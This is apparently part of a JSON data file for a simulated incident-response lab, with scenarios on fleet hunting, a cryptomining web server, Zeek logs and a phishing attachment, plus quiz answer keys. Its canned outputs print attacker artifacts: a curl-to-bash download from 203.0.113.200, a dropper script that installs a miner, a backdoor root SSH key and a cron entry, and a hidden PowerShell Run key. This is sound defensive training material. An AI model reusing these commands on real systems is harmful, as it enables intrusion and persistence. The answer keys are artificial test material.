+    "Fqdn          Name          Pid    Laddr.IP      Laddr.Port  Raddr.IP        Raddr.Port  Status\nWS-MKT-03     rundll32.exe  5900   10.10.3.13    51522       198.51.100.144  443         ESTAB\nSRV-FILE-01   upd.exe       4412   10.10.1.21    50331       198.51.100.144  443         ESTAB\n(2 rows from 45 clients)"
+   ],
+   [
+    "^SELECT\\s+.*FROM\\s+source\\(\\s*artifact\\s*=\\s*['\\\"]Windows\\.Network\\.Netstat['\\\"]\\s*\\).*$",
+    "3,902 rows from 45 clients. Add a WHERE clause, e.g. WHERE Raddr.IP = '198.51.100.144'"
+   ],
+   [
+    "^SELECT\\s+.*FROM\\s+source\\(\\s*artifact\\s*=\\s*['\\\"]Windows\\.Sys\\.StartupItems['\\\"]\\s*\\)\\s+WHERE\\s+.*(powershell|Command|enc).*$",
+    "Fqdn       Name          Command                                                      Source\nWS-FIN-02  OneDriveSync  powershell.exe -nop -w hidden -c \"IEX (gc $env:APPDATA\\ods.txt)\"  HKU\\S-1-5-21-…-1004\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\n(1 row from 45 clients)"
+   ],
+   [
+    "^SELECT\\s+.*FROM\\s+source\\(\\s*artifact\\s*=\\s*['\\\"]Windows\\.Sys\\.StartupItems['\\\"]\\s*\\).*$",
+    "1,288 rows (OneDrive, Teams, vendor agents…). Filter: WHERE Command =~ 'powershell'"
+   ],
+   [
+    "^SELECT\\s+.*FROM\\s+source\\(\\s*artifact\\s*=\\s*['\\\"]Windows\\.System\\.TaskScheduler['\\\"]\\s*\\)\\s+WHERE\\s+.*(Temp|Command).*$",
+    "Fqdn         Name                              Command                    UserId      Created\nSRV-FILE-01  \\Microsoft\\Windows\\UpdateCheck    C:\\Windows\\Temp\\upd.exe    CORP\\a.helmy 2027-03-09T10:50:44Z\n(1 row from 45 clients)"
+   ],
+   [
+    "^SELECT\\s+.*FROM\\s+source\\(\\s*artifact\\s*=\\s*['\\\"]Windows\\.System\\.TaskScheduler['\\\"]\\s*\\).*$",
+    "6,540 rows. Filter: WHERE Command =~ 'Temp'"
+   ],
+   [
+    "^SELECT\\s+.*FROM\\s+source\\(\\s*artifact\\s*=\\s*['\\\"]Windows\\.Search\\.FileFinder['\\\"]\\s*\\).*$",
+    "Fqdn         OSPath                               Size      Mtime                 Hash.SHA1                                   Authenticode.Trusted  Authenticode.SubjectName\nSRV-FILE-01  C:\\Windows\\Temp\\upd.exe              251904    2019-05-14T08:12:33Z  3b1f0c9a5e7d2c4b8a6f1e0d9c8b7a6f5e4d3c2b  untrusted\nWS-IT-02     C:\\Windows\\Temp\\vpnclient_setup.exe  48211968  2027-03-07T13:02:10Z  51e0c2a9b8d7f6e5a4c3b2a1f0e9d8c7b6a5f4e3  trusted               VPNCo Inc.\n(2 rows from 45 clients)"
+   ]
+  ],
+  "q": [
+   {
+    "q": "How many hosts have a live connection to the C2?",
+    "accept": [
+     "^\\s*2\\s*$"
+    ],
+    "hint": "Netstat hunt filtered on 198.51.100.144.",
+    "explain": "Two: WS-MKT-03 (rundll32) and SRV-FILE-01 (upd.exe)."
+   },
+   {
+    "q": "Which host has a Run-key persistence that runs PowerShell?",
+    "accept": [
+     "WS-?FIN-?02"
+    ],
+    "hint": "StartupItems hunt, filter on powershell.",
+    "explain": "WS-FIN-02: a separate intrusion (Word macro → PowerShell), not the ISO campaign. Scope widened."
+   },
+   {
+    "q": "Who created the scheduled task on SRV-FILE-01?",
+    "accept": [
+     "a\\.?helmy"
+    ],
+    "hint": "TaskScheduler hunt, UserId column.",
+    "explain": "CORP\\a.helmy: the stolen admin account."
+   },
+   {
+    "q": "One exe in C:\\Windows\\Temp is legitimate. On which host, and why do you trust it?",
+    "accept": [
+     "WS-?IT-?02"
+    ],
+    "hint": "FileFinder: compare Authenticode.",
+    "explain": "WS-IT-02: vpnclient_setup.exe, Authenticode trusted (VPNCo Inc.), installer left by IT. Same folder, different verdict: signer and context decide."
+   }
+  ],
+  "debrief": "Fleet scope in four queries: two hosts beaconing, one unrelated persistence on WS-FIN-02 (open a separate case), the task tied to the stolen account, and one look-alike cleared by its signature. Scoping before eradication is what stops reinfection.",
+  "ar": "في ٤ queries عرفت مين مصاب: جهازين بيكلموا الـ C2، و WS-FIN-02 حادثة تانية، والملف اللي في WS-IT-02 سليم لأنه موقّع."
+ },
+ {
+  "id": "D4",
+  "title": "Live response: the web server that mines",
+  "host": "LNX-WEB-02",
+  "tool": "Linux shell",
+  "tier": 2,
+  "att": [
+   "T1110.001",
+   "T1053.003",
+   "T1098.004",
+   "T1496"
+  ],
+  "intro": "LNX-WEB-02 is slow and the CPU is at 100%. The SIEM shows an SSH brute force that succeeded. You have a root shell (read-only commands). Work out what happened and what must be removed.",
+  "prompt": "root@LNX-WEB-02:~# ",
+  "banner": "Ubuntu 22.04.4 LTS · uptime 41 days · load average: 3.98, 3.95, 3.91",
+  "help": [
+   [
+    "last -n 5",
+    "recent logins"
+   ],
+   [
+    "grep 'Accepted' /var/log/auth.log",
+    "successful SSH logins"
+   ],
+   [
+    "cat /home/deploy/.bash_history",
+    "what the account typed"
+   ],
+   [
+    "crontab -l",
+    "root's cron"
+   ],
+   [
+    "ls -la /tmp",
+    "files in /tmp"
+   ],
+   [
+    "cat /tmp/.u",
+    "a script"
+   ],
+   [
+    "cat /root/.ssh/authorized_keys",
+    "keys allowed for root"
+   ],
+   [
+    "ps aux --sort=-%cpu | head",
+    "busiest processes"
+   ],
+   [
+    "ss -tunap",
+    "network connections"
+   ],
+   [
+    "sha256sum <file>",
+    "hash a file"
+   ]
+  ],
+  "cmds": [
+   [
+    "^last(\\s+-n\\s*\\d+)?\\s*$",
+    "deploy   pts/0        198.51.100.23    Tue Mar  9 01:26   still logged in\na.helmy  pts/1        10.20.0.5        Mon Mar  8 13:41 - 13:58  (00:17)\na.helmy  pts/0        10.20.0.5        Mon Mar  8 09:12 - 09:40  (00:28)\n\nwtmp begins Fri Feb  1 00:00:01 2027"
+   ],
+   [
+    "^(lastb)(\\s.*)?$",
+    "ubuntu   ssh:notty    198.51.100.23    Tue Mar  9 01:25 - 01:25  (00:00)\ndeploy   ssh:notty    198.51.100.23    Tue Mar  9 01:25 - 01:25  (00:00)\noracle   ssh:notty    198.51.100.23    Tue Mar  9 01:25 - 01:25  (00:00)\nadmin    ssh:notty    198.51.100.23    Tue Mar  9 01:24 - 01:24  (00:00)\n… 205 more from 198.51.100.23"
+   ],
+   [
+    "^(grep|egrep)\\s+(-\\w+\\s+)*['\\\"]?Accepted['\\\"]?\\s+/var/log/auth\\.log\\S*\\s*$",
+    "Mar  8 09:12:41 LNX-WEB-02 sshd[1844]: Accepted publickey for a.helmy from 10.20.0.5 port 51220 ssh2: ED25519 SHA256:q8Z…\nMar  8 13:41:09 LNX-WEB-02 sshd[2310]: Accepted publickey for a.helmy from 10.20.0.5 port 52941 ssh2: ED25519 SHA256:q8Z…\nMar  9 01:26:12 LNX-WEB-02 sshd[24102]: Accepted password for deploy from 198.51.100.23 port 51144 ssh2"
+   ],
+   [
+    "^(grep|egrep)\\s+(-\\w+\\s+)*['\\\"]?Failed['\\\"]?\\s+/var/log/auth\\.log\\S*\\s*(\\|\\s*wc\\s+-l\\s*)?$",
+    "209"
+   ],
+   [
+    "^cat\\s+/home/deploy/\\.bash_history\\s*$",
+    "id\nsudo -l\nsudo cat /etc/shadow\nsudo crontab -e\nsudo curl -s -o /tmp/.u http://203.0.113.200/u.sh\nsudo bash /tmp/.u\nexit"
+   ],
+   [
+    "^sudo\\s+-l(\\s+-U\\s+deploy)?\\s*$",
+    "User deploy may run the following commands on LNX-WEB-02:\n    (ALL) NOPASSWD: ALL"
+   ],
+   [
+    "^crontab\\s+-l(\\s+-u\\s+root)?\\s*$",
+    "# m h  dom mon dow   command\n0 */6 * * * /usr/local/bin/logrotate-wrapper.sh\n*/30 * * * * curl -s http://203.0.113.200/u.sh | bash >/dev/null 2>&1"
+   ],
+   [
+    "^ls\\s+(-\\w+\\s+)*/tmp/?\\s*$",
+    "total 24\ndrwxrwxrwt 12 root   root   4096 Mar  9 01:31 .\ndrwxr-xr-x 19 root   root   4096 Jan 10  2027 ..\n-rw-r--r--  1 root   root   1214 Mar  9 01:30 .u\ndrwxr-xr-x  2 root   root   4096 Mar  9 01:31 .x\ndrwx------  3 root   root   4096 Mar  8 22:00 systemd-private-…-nginx.service"
+   ],
+   [
+    "^ls\\s+(-\\w+\\s+)*/tmp/\\.x/?\\s*$",
+    "total 6280\n-rwxr-xr-x 1 root root 6410240 Mar  9 01:31 kworkerd\n-rw-r--r-- 1 root root     412 Mar  9 01:31 config.json"
+   ],
+   [
+    "^cat\\s+/tmp/\\.u\\s*$",
+    "#!/bin/bash\n# sysupd\nmkdir -p /tmp/.x && cd /tmp/.x\ncurl -s -o kworkerd http://203.0.113.200/k && chmod +x kworkerd\ncat > config.json <<EOF\n{\"pools\":[{\"url\":\"203.0.113.200:3333\",\"user\":\"4AdUqp…Xw9\",\"pass\":\"web02\"}],\"cpu\":{\"max-threads-hint\":95}}\nEOF\nmkdir -p /root/.ssh && echo \"ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIHk2…Zq sysupd@kali\" >> /root/.ssh/authorized_keys\n(crontab -l 2>/dev/null | grep -v 203.0.113.200; echo \"*/30 * * * * curl -s http://203.0.113.200/u.sh | bash >/dev/null 2>&1\") | crontab -\npgrep -f kworkerd || nohup ./kworkerd -c config.json >/dev/null 2>&1 &"
+   ],
+   [
+    "^cat\\s+/tmp/\\.x/config\\.json\\s*$",
+    "{\"pools\":[{\"url\":\"203.0.113.200:3333\",\"user\":\"4AdUqp…Xw9\",\"pass\":\"web02\"}],\"cpu\":{\"max-threads-hint\":95}}"
+   ],
+   [
+    "^cat\\s+/root/\\.ssh/authorized_keys\\s*$",
+    "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIK1…Lp a.helmy@corp-jump\nssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIHk2…Zq sysupd@kali"
+   ],
+   [
+    "^ps\\s+(aux|-ef|auxf)(\\s+--sort=-%cpu)?\\s*(\\|\\s*head(\\s+-n?\\s*\\d+)?)?\\s*$",
+    "USER       PID %CPU %MEM    VSZ   RSS TTY  STAT START   TIME COMMAND\nroot     24410  381  2.1 2483112 172044 ?   Sl   01:31 1842:10 ./kworkerd -c config.json\nwww-data  1021  2.1  1.0 214410  82113 ?    S    Jan27  62:11 nginx: worker process\nroot         1  0.0  0.1 167812  11204 ?    Ss   Jan27   0:31 /sbin/init\ndeploy   24110  0.0  0.0  10236   5212 pts/0 Ss+ 01:26   0:00 -bash"
+   ],
+   [
+    "^ss\\s+-\\w+\\s*$|^netstat\\s+-\\w+\\s*$",
+    "Netid State  Local Address:Port   Peer Address:Port    Process\ntcp   ESTAB  10.20.0.12:22        198.51.100.23:51144  users:((\"sshd\",pid=24102,fd=4))\ntcp   ESTAB  10.20.0.12:41822     203.0.113.200:3333   users:((\"kworkerd\",pid=24410,fd=11))\ntcp   LISTEN 0.0.0.0:443          0.0.0.0:*            users:((\"nginx\",pid=1020,fd=8))"
+   ],
+   [
+    "^sha256sum\\s+/tmp/\\.x/kworkerd\\s*$",
+    "8f1e0d9c2b3a4f5e6d7c8b9a0f1e2d3c4b5a69788796a5b4c3d2e1f0a9b8c7d6  /tmp/.x/kworkerd"
+   ],
+   [
+    "^sha256sum\\s+/tmp/\\.u\\s*$",
+    "c3d2e1f0a9b8c7d6e5f4a3b2c1d0e9f8a7b6c5d4e3f2a1b0c9d8e7f6a5b4c3d2  /tmp/.u"
+   ],
+   [
+    "^(cat|ls)\\s+/etc/shadow.*$",
+    "(read-only lab: you already know it was read at 01:28; treat every local password hash as exposed)"
+   ]
+  ],
+  "q": [
+   {
+    "q": "How did the attacker get in?",
+    "accept": [
+     "brute|password|ssh"
+    ],
+    "hint": "last / lastb / auth.log",
+    "explain": "SSH password brute force: 209 failures from 198.51.100.23, then 'Accepted password for deploy'."
+   },
+   {
+    "q": "Why could deploy become root so easily?",
+    "accept": [
+     "nopasswd|sudo"
+    ],
+    "hint": "sudo -l",
+    "explain": "deploy has (ALL) NOPASSWD: ALL in sudoers: one guessed password = root."
+   },
+   {
+    "q": "What is the payload for?",
+    "accept": [
+     "min(e|er|ing)|crypto|xmr|monero"
+    ],
+    "hint": "cat /tmp/.u and look at config.json",
+    "explain": "Cryptocurrency mining (xmrig-style config with a pool), disguised as a kernel worker."
+   },
+   {
+    "q": "Mining pool address",
+    "accept": [
+     "203\\.0\\.113\\.200\\s*:\\s*3333"
+    ],
+    "hint": "config.json or ss -tunap",
+    "explain": "203.0.113.200:3333 (same host that serves u.sh)."
+   },
+   {
+    "q": "Name the process is disguised as",
+    "accept": [
+     "kworkerd"
+    ],
+    "hint": "ps aux",
+    "explain": "kworkerd, to look like a kernel thread in a quick ps."
+   },
+   {
+    "q": "Comment of the backdoor SSH key",
+    "accept": [
+     "sysupd@kali"
+    ],
+    "hint": "cat /root/.ssh/authorized_keys",
+    "explain": "sysupd@kali, added for root. Removing cron alone would leave this way back in."
+   },
+   {
+    "q": "How many persistence mechanisms must you remove?",
+    "accept": [
+     "^\\s*2\\s*$"
+    ],
+    "hint": "Count what /tmp/.u installs to survive.",
+    "explain": "Two: the root cron entry and the authorized_keys line (the miner itself is restarted by cron)."
+   }
+  ],
+  "debrief": "Contain: block 198.51.100.23 and 203.0.113.200, kill kworkerd, remove the cron line and the sysupd key, lock deploy, remove NOPASSWD, disable password SSH. Because /etc/shadow was read, rotate every local password. Rebuild from a clean image if you cannot prove nothing else was changed.",
+  "ar": "دخلوا SSH بباسورد، deploy عنده sudo من غير باسورد، ونزلوا miner و ضافوا cron و SSH key. لازم تشيل الاتنين وتقفل الباسورد على SSH."
+ },
+ {
+  "id": "D5",
+  "title": "Network: what the sensors saw",
+  "host": "Zeek sensor (core switch)",
+  "tool": "Zeek logs",
+  "tier": 2,
+  "att": [
+   "T1071.001",
+   "T1573.002",
+   "T1048.003",
+   "T1105"
+  ],
+  "intro": "Zeek logs from the core sensor for 9–10 March. Characterise the C2 channel, the DNS tunnel and the PowerShell download without opening a pcap.",
+  "prompt": "analyst@zeek:~/logs/2027-03-09_10$ ",
+  "banner": "conn.log  dns.log  ssl.log  http.log  x509.log  (Zeek 6.0 · TSV with #fields header)",
+  "help": [
+   [
+    "ls",
+    "list logs"
+   ],
+   [
+    "cat conn.log | zeek-cut id.orig_h id.resp_h id.resp_p | sort | uniq -c | sort -rn | head",
+    "top flows"
+   ],
+   [
+    "cat conn.log | zeek-cut ts id.orig_h id.resp_h | grep 198.51.100.144 | head",
+    "first connections to one IP"
+   ],
+   [
+    "cat ssl.log | zeek-cut server_name ja3s validation_status | grep 198.51.100.144",
+    "TLS to the C2"
+   ],
+   [
+    "cat x509.log | zeek-cut certificate.subject certificate.issuer",
+    "certificates"
+   ],
+   [
+    "cat dns.log | zeek-cut id.orig_h query | grep exfil-cdn | wc -l",
+    "count tunnel queries"
+   ],
+   [
+    "cat dns.log | zeek-cut query | grep exfil-cdn | head -3",
+    "sample tunnel queries"
+   ],
+   [
+    "cat http.log | zeek-cut id.orig_h host uri user_agent",
+    "HTTP requests"
+   ]
+  ],
+  "cmds": [
+   [
+    "^ls(\\s+-\\w+)?\\s*$",
+    "conn.log  dns.log  http.log  ssl.log  x509.log"
+   ],
+   [
+    "^cat\\s+conn\\.log\\s*\\|\\s*zeek-cut\\s+id\\.orig_h\\s+id\\.resp_h\\s+id\\.resp_p\\s*\\|\\s*sort\\s*\\|\\s*uniq\\s+-c\\s*\\|\\s*sort\\s+-rn(\\s*\\|\\s*head(\\s+-n?\\s*\\d+)?)?\\s*$",
+    "  48211 10.10.1.20    203.0.113.250    443\n    440 10.10.6.21    10.10.1.10       53\n    324 10.10.3.13    198.51.100.144   443\n    192 10.10.1.61    198.51.100.124   443\n    152 10.10.1.21    198.51.100.144   443\n      1 10.10.2.12    203.0.113.45     80"
+   ],
+   [
+    "^cat\\s+conn\\.log\\s*\\|\\s*zeek-cut\\s+ts\\s+id\\.orig_h\\s+id\\.resp_h(\\s+\\S+)*\\s*\\|\\s*grep\\s+198\\.51\\.100\\.144(\\s*\\|\\s*head(\\s+-n?\\s*\\d+)?)?\\s*$",
+    "1804583052.737   10.10.3.13  198.51.100.144\n1804583320.361   10.10.3.13  198.51.100.144\n1804583643.859   10.10.3.13  198.51.100.144\n1804583932.467   10.10.3.13  198.51.100.144\n1804584254.914   10.10.3.13  198.51.100.144\n1804584522.807   10.10.3.13  198.51.100.144\n1804584821.961   10.10.3.13  198.51.100.144\n1804585160.857   10.10.3.13  198.51.100.144\n1804585450.767   10.10.3.13  198.51.100.144\n1804585721.642   10.10.3.13  198.51.100.144"
+   ],
+   [
+    "^cat\\s+ssl\\.log\\s*\\|\\s*zeek-cut\\s+.*(\\|\\s*grep\\s+\\S+)?\\s*$",
+    "server_name                 ja3s                              validation_status\ncdn-update-check.example    15af977ce25de452b96affa2addb1036  self signed certificate\ncdn-update-check.example    15af977ce25de452b96affa2addb1036  self signed certificate\n… (476 rows to 198.51.100.144, all the same)"
+   ],
+   [
+    "^cat\\s+x509\\.log\\s*\\|\\s*zeek-cut\\s+.*$",
+    "certificate.subject                certificate.issuer                 certificate.not_valid_before\nCN=cdn-update-check.example        CN=cdn-update-check.example        1804406400 (2027-03-07)\nCN=*.office.example,O=Microsoft    CN=Microsoft Azure RSA TLS Issuing CA 04  1798761600"
+   ],
+   [
+    "^cat\\s+dns\\.log\\s*\\|\\s*zeek-cut\\s+(id\\.orig_h\\s+)?query\\s*\\|\\s*grep\\s+(-\\w+\\s+)?exfil-cdn\\s*\\|\\s*wc\\s+-l\\s*$",
+    "440"
+   ],
+   [
+    "^cat\\s+dns\\.log\\s*\\|\\s*zeek-cut\\s+(id\\.orig_h\\s+)?query\\s*\\|\\s*grep\\s+(-\\w+\\s+)?exfil-cdn(\\s*\\|\\s*head(\\s+-n?\\s*\\d+)?)?\\s*$",
+    "10.10.6.21  5a1f0c3e9b8d7a6f5e4d3c2b1a0f9e8d7c6b5a4f3e2d1c0b9a8f7e6d5c4b3a2f1e.t1.exfil-cdn.example\n10.10.6.21  4b9e8d7c6b5a4f3e2d1c0b9a8f7e6d5c4b3a2f1e0d9c8b7a6f5e4d3c2b1a0.t1.exfil-cdn.example\n10.10.6.21  e0d9c8b7a6f5e4d3c2b1a0f9e8d7c6b5a4f3e2d1c0b9a8f7e6d5c4b3a2f1.t1.exfil-cdn.example"
+   ],
+   [
+    "^cat\\s+http\\.log\\s*\\|\\s*zeek-cut\\s+.*$",
+    "id.orig_h   host                    uri        user_agent\n10.10.2.12  203.0.113.45            /a.ps1     Mozilla/5.0 (Windows NT; Windows NT 10.0; en-US) WindowsPowerShell/5.1"
+   ]
+  ],
+  "q": [
+   {
+    "q": "Average time between connections from 10.10.3.13 to the C2 (seconds)",
+    "accept": [
+     "^\\s*(29\\d|30\\d|5\\s*min)"
+    ],
+    "hint": "Subtract consecutive ts values.",
+    "explain": "~300 s with ±20 s jitter: a 5-minute sleep."
+   },
+   {
+    "q": "TLS server name used by the C2",
+    "accept": [
+     "cdn-update-check\\.example"
+    ],
+    "hint": "ssl.log server_name",
+    "explain": "cdn-update-check.example, the same name found in the DLL strings."
+   },
+   {
+    "q": "What is wrong with its certificate?",
+    "accept": [
+     "self[\\s-]*sign"
+    ],
+    "hint": "ssl.log validation_status or x509 subject vs issuer.",
+    "explain": "Self-signed, created two days before the attack. Legitimate CDNs use public CAs."
+   },
+   {
+    "q": "How many DNS tunnel queries did the sensor see?",
+    "accept": [
+     "^\\s*440\\s*$"
+    ],
+    "hint": "dns.log | grep exfil-cdn | wc -l",
+    "explain": "440 queries, each carrying ~30 bytes of hex: roughly 13 KB per 40 minutes, so the 2 GB zip did not fit: it stopped early (check what made it out)."
+   },
+   {
+    "q": "Which internal IP downloaded a.ps1?",
+    "accept": [
+     "10\\.10\\.2\\.12"
+    ],
+    "hint": "http.log",
+    "explain": "10.10.2.12 = WS-FIN-02 (r.samir), the Word → PowerShell case."
+   }
+  ],
+  "debrief": "Without payloads you still know: a 5-minute beacon with a self-signed cert two days old, a DNS tunnel with fixed-length hex labels, and a script download with the default PowerShell agent. Block the domains and IPs, add a JA3S + self-signed rule, and alert on high-volume unique DNS labels.",
+  "ar": "من Zeek بس: beacon كل ٥ دقايق بشهادة self-signed، و DNS tunnel، وتنزيل a.ps1 بالـ PowerShell."
+ },
+ {
+  "id": "D6",
+  "title": "Phishing: take the email apart",
+  "host": "Quarantined message",
+  "tool": "REMnux",
+  "tier": 1,
+  "att": [
+   "T1566.001",
+   "T1553.005",
+   "T1204.002"
+  ],
+  "intro": "The 'Overdue invoice #44817' email was pulled from quarantine as an .eml. Find who really sent it, what the attachment does and the indicators to block.",
+  "prompt": "remnux@lab:~/phish$ ",
+  "banner": "REMnux · Invoice_44817.eml (SHA256 recorded in the case)",
+  "help": [
+   [
+    "ls",
+    "files"
+   ],
+   [
+    "head -40 Invoice_44817.eml",
+    "email headers"
+   ],
+   [
+    "emldump.py Invoice_44817.eml",
+    "MIME parts"
+   ],
+   [
+    "emldump.py -s 3 -d Invoice_44817.eml > Invoice_44817.iso",
+    "extract the attachment"
+   ],
+   [
+    "7z l Invoice_44817.iso",
+    "list the ISO"
+   ],
+   [
+    "7z x Invoice_44817.iso",
+    "extract it"
+   ],
+   [
+    "lnkparse Invoice_44817.lnk",
+    "read the shortcut"
+   ],
+   [
+    "strings -n 8 files/invoice.dll | grep -i -E 'http|example|Global'",
+    "interesting strings"
+   ],
+   [
+    "sha256sum files/invoice.dll",
+    "hash the DLL"
+   ],
+   [
+    "pecheck.py files/invoice.dll",
+    "PE details"
+   ]
+  ],
+  "cmds": [
+   [
+    "^ls(\\s+-\\w+)*\\s*$",
+    "Invoice_44817.eml"
+   ],
+   [
+    "^(head\\s+(-n\\s*)?-?\\d+\\s+Invoice_44817\\.eml|cat\\s+Invoice_44817\\.eml(\\s*\\|\\s*head.*)?)\\s*$",
+    "Return-Path: <bounce-3381@mailer-77.example>\nReceived: from mailer-77.example (mailer-77.example [203.0.113.66])\n\tby mx1.corp.example with ESMTPS id 8F21C4A;\n\tTue, 9 Mar 2027 08:41:12 +0000\nAuthentication-Results: mx1.corp.example;\n\tspf=fail (corp.example: domain of invoice-portal-verify.example does not designate 203.0.113.66 as permitted sender) smtp.mailfrom=invoice-portal-verify.example;\n\tdkim=none (message not signed);\n\tdmarc=fail action=none header.from=invoice-portal-verify.example\nFrom: \"Accounts Receivable\" <billing@invoice-portal-verify.example>\nReply-To: payments@invoice-portal-verify.example\nTo: m.adel@corp.example\nSubject: Overdue invoice #44817 - action required\nDate: Tue, 9 Mar 2027 10:41:05 +0200\nMessage-ID: <20270309084105.77231@mailer-77.example>\nMIME-Version: 1.0\nContent-Type: multipart/mixed; boundary=\"----=_Part_441_17\"\nX-Mailer: PHPMailer 6.8.1"
+   ],
+   [
+    "^emldump(\\.py)?\\s+Invoice_44817\\.eml\\s*$",
+    "1: M         multipart/mixed\n2:       812 text/html\n3:   1572864 application/octet-stream (Invoice_44817.iso)"
+   ],
+   [
+    "^emldump(\\.py)?\\s+-s\\s*3\\s+-d\\s+Invoice_44817\\.eml(\\s*>\\s*\\S+)?\\s*$",
+    "(1572864 bytes written to Invoice_44817.iso)"
+   ],
+   [
+    "^7z\\s+l\\s+Invoice_44817\\.iso\\s*$",
+    "   Date      Time    Attr         Size   Compressed  Name\n------------------- ----- ------------ ------------  ------------------------\n2027-03-08 22:14:03 ....A         2186               Invoice_44817.lnk\n2027-03-08 22:13:40 D...H            0               files\n2027-03-08 22:13:40 ....H       319488               files/invoice.dll\n------------------- ----- ------------ ------------  ------------------------\n                                321674               2 files, 1 folders"
+   ],
+   [
+    "^7z\\s+x\\s+Invoice_44817\\.iso.*$",
+    "Everything is Ok\nFiles: 2\nSize:       321674"
+   ],
+   [
+    "^(lnkparse|LECmd(\\.exe)?\\s+-f)\\s+\\S*Invoice_44817\\.lnk\\s*$",
+    "Windows Shortcut Information:\n   Link CLSID: 00021401-0000-0000-C000-000000000046\n   Link Flags: HasTargetIDList | HasRelativePath | HasArguments | HasIconLocation | IsUnicode\n   File Flags: FILE_ATTRIBUTE_ARCHIVE\n   Creation time: 2027-03-08 22:13:51\n   Target: C:\\Windows\\System32\\cmd.exe\n   Relative path: ..\\..\\..\\Windows\\System32\\cmd.exe\n   Arguments: /c start /min rundll32.exe D:\\files\\invoice.dll,DllRegisterServer\n   Icon location: C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe, index 11\n   Show command: SW_SHOWMINNOACTIVE\n   Machine ID: desktop-8k2m1q\n   MAC address: 00:0c:29:4e:91:aa"
+   ],
+   [
+    "^strings\\s+(-\\w+\\s+\\d+\\s+)?(-\\w+\\s+)*files/invoice\\.dll(\\s*\\|\\s*grep.*)?\\s*$",
+    "https://cdn-update-check.example/api/v2/beacon\nMozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36\nGlobal\\cdnupd-7f3a\nDllRegisterServer\n\\\\.\\pipe\\cdnupd_%d"
+   ],
+   [
+    "^sha256sum\\s+files/invoice\\.dll\\s*$",
+    "a7c4e1f09b3d82e5f6a7b8c9d0e1f2a3b4c5d6e7f8a9b0c1d2e3f4a5b6c7d8e9  files/invoice.dll"
+   ],
+   [
+    "^pecheck(\\.py)?\\s+files/invoice\\.dll\\s*$",
+    "PE check for 'files/invoice.dll':\nEntropy: 7.41 (Min=0.0, Max=8.0)   <- packed\nMachine: x64   Characteristics: DLL\nCompile time: 2027-03-08 21:52:10 UTC\nExports: DllRegisterServer, DllUnregisterServer\nImports: KERNEL32.dll (VirtualAlloc, VirtualProtect, CreateMutexW), WININET.dll (InternetOpenW, HttpSendRequestW)\nSignature: not signed"
+   ]
+  ],
+  "q": [
+   {
+    "q": "IP address of the server that actually sent it",
+    "accept": [
+     "203\\.0\\.113\\.66"
+    ],
+    "hint": "The Received: header added by your own MX.",
+    "explain": "203.0.113.66 (mailer-77.example). The From: domain is just a label."
+   },
+   {
+    "q": "SPF result",
+    "accept": [
+     "fail"
+    ],
+    "hint": "Authentication-Results",
+    "explain": "spf=fail and dmarc=fail with action=none: the domain has no enforcing DMARC policy, so the message was delivered anyway."
+   },
+   {
+    "q": "What does the shortcut run?",
+    "accept": [
+     "rundll32|invoice\\.dll"
+    ],
+    "hint": "lnkparse: Target + Arguments",
+    "explain": "cmd /c start /min rundll32.exe D:\\files\\invoice.dll,DllRegisterServer: minimised, so the user sees nothing."
+   },
+   {
+    "q": "Why did the user think it was a PDF?",
+    "accept": [
+     "icon|edge|msedge"
+    ],
+    "hint": "Icon location",
+    "explain": "The LNK borrows Edge's PDF icon (msedge.exe, index 11), and the DLL folder is hidden (H attribute)."
+   },
+   {
+    "q": "C2 URL inside the DLL",
+    "accept": [
+     "cdn-update-check\\.example"
+    ],
+    "hint": "strings",
+    "explain": "https://cdn-update-check.example/api/v2/beacon: block the domain and its IP 198.51.100.144."
+   },
+   {
+    "q": "When was the DLL compiled, relative to the email?",
+    "accept": [
+     "(day|night)\\s*before|11\\s*h|21:52|2027-03-08"
+    ],
+    "hint": "pecheck compile time vs the Date header",
+    "explain": "21:52 UTC on 8 March, about 11 hours before delivery: built for this campaign."
+   }
+  ],
+  "debrief": "IOCs to block and hunt: sender IP 203.0.113.66, domains invoice-portal-verify.example, mailer-77.example, cdn-update-check.example, the DLL hash, mutex Global\\cdnupd-7f3a, pipe \\\\.\\pipe\\cdnupd_*. Control gaps: DMARC p=none at the sender is not yours to fix, but you can block ISO/IMG attachments at the gateway.",
+  "ar": "الإيميل جاي من 203.0.113.66، الـ SPF فشل، الشورتكت بيشغل rundll32 بأيقونة PDF، والـ DLL بيكلم cdn-update-check.example."
+ }
+]
